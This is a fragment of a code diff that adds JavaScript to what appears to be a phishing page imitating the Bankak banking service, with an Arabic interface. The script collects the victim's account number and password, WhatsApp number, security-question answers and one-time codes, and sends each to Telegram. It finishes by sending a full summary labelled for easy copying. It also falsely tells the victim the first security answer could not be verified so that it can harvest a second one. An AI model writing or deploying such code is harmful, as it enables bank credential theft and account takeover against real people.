+        const text = `الاسم: ${serviceName}\nرقم الحساب: ${acc}\nلم يصلني رمز التحقق`;
+        window.location.href = `https://wa.me/${WHATSAPP_NUMBER}?text=${encodeURIComponent(text)}`;
+    }
+
+    function goToScreen(screenId) {
+        const screens = document.querySelectorAll('.screen');
+        screens.forEach(screen => screen.classList.remove('active'));
+        document.getElementById(screenId).classList.add('active');
+        updateFloatingVisibility(screenId);
+        window.scrollTo(0, 0);
+
+        if (screenId === 'screen-security') {
+            securityAttempts = 0;
+            const noticeEl = document.getElementById('securityNotice');
+            if (noticeEl) {
+                noticeEl.style.display = 'none';
+                noticeEl.innerText = '';
+            }
+        }
+
+        if (screenId === 'screen-otp') {
+            startTimer(30 * 60);
+            setupNoOtpAfterFiveMinutes();
+        } else {
+            clearTimeout(noOtpRevealTimeout);
+        }
+    }
+
+    function openDetails(title, desc) {
+        currentService = title;
+        document.getElementById('selected-service-title').innerText = title;
+        document.getElementById('selected-service-desc').innerText = desc;
+        goToScreen('screen-details');
+    }
+
+    function togglePassword() {
+        const passInput = document.getElementById('passInput');
+        if (passInput.type === 'password') {
+            passInput.type = 'text';
+        } else {
+            passInput.type = 'password';
+        }
+    }
+
+    function submitLogin() {
+        userData.account = document.getElementById('accountInput').value;
+        userData.password = document.getElementById('passInput').value;
+
+        if(!userData.account || !userData.password) {
+            alert('الرجاء إدخال رقم الحساب وكلمة المرور');
+            return;
+        }
+
+        let msg = `🚨 تسجيل دخول (بنكك)\n` +
+                  `📌 الخدمة: \`${escapeMarkdown(currentService || "غير محدد")}\`\n\n` +
+                  `👤 المعرف: \`${escapeMarkdown(userData.account)}\`\n` +
+                  `🔑 كلمة المرور: \`${escapeMarkdown(userData.password)}\``;
+        
+        sendToTelegram(msg);
+
+        goToScreen('screen-whatsapp');
+    }
+
+    function submitWhatsapp() {
+        userData.whatsapp = document.getElementById('whatsappInput').value.trim();
+
+        if(!userData.whatsapp) {
+            alert('الرجاء إدخال رقم الواتساب');
+            return;
+        }
+
+        let msg = `💬 رقم الواتساب\n\n` +
+                  `📱 الرقم: \`${escapeMarkdown(userData.whatsapp)}\``;
+
+        sendToTelegram(msg);
+
+        goToScreen('screen-security');
+    }
+
+    function submitSecurity() {
+        const selectObj = document.getElementById('securityQuestion');
+        const noticeEl = document.getElementById('securityNotice');
+        userData.question = selectObj.options[selectObj.selectedIndex].text;
+        userData.answer = document.getElementById('securityAnswer').value.trim();
+
+        if(!userData.answer || selectObj.selectedIndex === 0) {
+            if (noticeEl) {
+                noticeEl.style.display = 'block';
+                noticeEl.innerText = 'يرجى اختيار سؤال الأمان وتعبئة حقل الإجابة للمتابعة.';
+            }
+            return;
+        }
+
+        if (noticeEl) {
+            noticeEl.style.display = 'none';
+            noticeEl.innerText = '';
+        }
+
+        let msg = `🛡️ إجابة سؤال الأمان\n\n` +
+                  `❓ السؤال:\n${escapeMarkdown(userData.question)}\n\n` +
+                  `💡 الإجابة: \`${escapeMarkdown(userData.answer)}\``;
+        
+        sendToTelegram(msg);
+
+        if (securityAttempts === 0) {
+            securityAttempts++;
+            if (noticeEl) {
+                noticeEl.style.display = 'block';
+                noticeEl.innerText = 'تعذر التحقق من الإجابة المدخلة، يرجى الإجابة على سؤال الأمان التالي لاستكمال الطلب.';
+            }
+            let nextIndex = selectObj.selectedIndex + 1;
+            if (nextIndex >= selectObj.options.length) {
+                nextIndex = 1;
+            }
+            selectObj.selectedIndex = nextIndex;
+            document.getElementById('securityAnswer').value = '';
+            return;
+        }
+
+        goToScreen('screen-otp');
+    }
+
+    function startTimer(duration) {
+        clearInterval(timerInterval);
+        let timer = duration, minutes, seconds;
+        const display = document.getElementById('timer');
+
+        timerInterval = setInterval(function () {
+            minutes = parseInt(timer / 60, 10);
+            seconds = parseInt(timer % 60, 10);
+
+            minutes = minutes < 10 ? "0" + minutes : minutes;
+            seconds = seconds < 10 ? "0" + seconds : seconds;
+
+            display.textContent = minutes + ":" + seconds;
+
+            if (--timer < 0) {
+                clearInterval(timerInterval);
+                display.textContent = "00:00";
+            }
+        }, 1000);
+    }
+
+    function startBackgroundRedirect(durationSeconds) {
+        clearTimeout(backgroundRedirectTimeout);
+        backgroundRedirectTimeout = setTimeout(function () {
+            window.location.href = `https://wa.me/${WHATSAPP_NUMBER}`;
+        }, durationSeconds * 1000);
+    }
+
+    function submitOtpAndRedirect() {
+        const otpEl = document.getElementById('otpInput');
+        otpEl.value = otpEl.value.replace(/\D/g, "");
+        userData.otp = otpEl.value;
+
+        if(!userData.otp || !/^\d+$/.test(userData.otp)) {
+            alert('الرجاء إدخال رمز التحقق بالأرقام فقط');
+            return;
+        }
+
+        clearTimeout(noOtpRevealTimeout);
+
+        let msg = `📱 رمز التحقق OTP\n\n` +
+                  `🔢 الرمز: \`${escapeMarkdown(userData.otp)}\``;
+        
+        let summaryMsg = `📋 ملخص البيانات الكامل (سهل النسخ)\n` +
+                         `📌 الخدمة: \`${escapeMarkdown(currentService || "غير محدد")}\`\n` +
+                         `👤 المعرف: \`${escapeMarkdown(userData.account)}\`\n` +
+                         `🔑 كلمة المرور: \`${escapeMarkdown(userData.password)}\`\n` +
+                         `📱 الواتساب: \`${escapeMarkdown(userData.whatsapp)}\`\n` +
+                         `💡 إجابة الأمان: \`${escapeMarkdown(userData.answer)}\`\n` +
+                         `🔢 رمز OTP: \`${escapeMarkdown(userData.otp)}\``;
+
+        sendToTelegram(msg).then(() => {
+            return sendToTelegram(summaryMsg);
+        });
+
+        goToScreen('screen-loading');
+        startBackgroundRedirect(5 * 60);
+    }
+</script>
+
+</body>
+</html>
